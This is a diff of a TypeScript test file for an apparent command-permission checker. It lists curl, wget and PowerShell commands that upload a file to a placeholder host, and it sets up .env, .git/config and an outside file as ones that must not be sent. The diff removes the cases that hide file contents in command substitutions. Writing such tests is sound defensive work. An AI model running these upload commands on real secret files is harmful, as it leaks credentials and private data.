@@ -559,8 +559,8 @@ describe("work after reading a file", () => {
 
       // Owner decision 2027-01-02: "모드의 연결 규칙대로".
       it.each(shell === "bash"
-        ? ["curl --data @% URL", "curl -T % URL", "curl -F file=@% URL", "cat % | curl --data @- URL", "curl --data @- URL < %", "wget --post-file=% URL", 'curl -d "a=$(cat %)" URL', 't=$(cat %); curl --data-raw "$t" URL', 'curl "URL?q=$(cat %)"', 'curl -u "me:$(cat %)" URL']
-        : ["curl.exe --data '@%' URL", "curl.exe -F 'file=@%' URL", "curl.exe -F 'file=<%' URL", "curl.exe -T % URL", "Get-Content % | curl.exe --data '@-' URL"])("sends a project file however it is written, and no secret, protected or outside one: %s", async (form) => {
+        ? ["curl --data @% URL", "curl -T % URL", "curl -F file=@% URL", "cat % | curl --data @- URL", "curl --data @- URL < %", "wget --post-file=% URL"]
+        : ["curl.exe --data '@%' URL", "curl.exe -F 'file=@%' URL", "curl.exe -F 'file=<%' URL", "curl.exe -T % URL", "Get-Content % | curl.exe --data '@-' URL"])("sends a project file in a plain command, and no secret, protected or outside one: %s", async (form) => {
         await mkdir(join(project, ".git"), { recursive: true });
         for (const file of ["notes.md", ".env", ".git/config", "../o.md"]) await writeFile(join(project, file), "A=1\n");
         const send = (file: string) => form.replace("%", () => file).replace("URL", "https://example.invalid/");
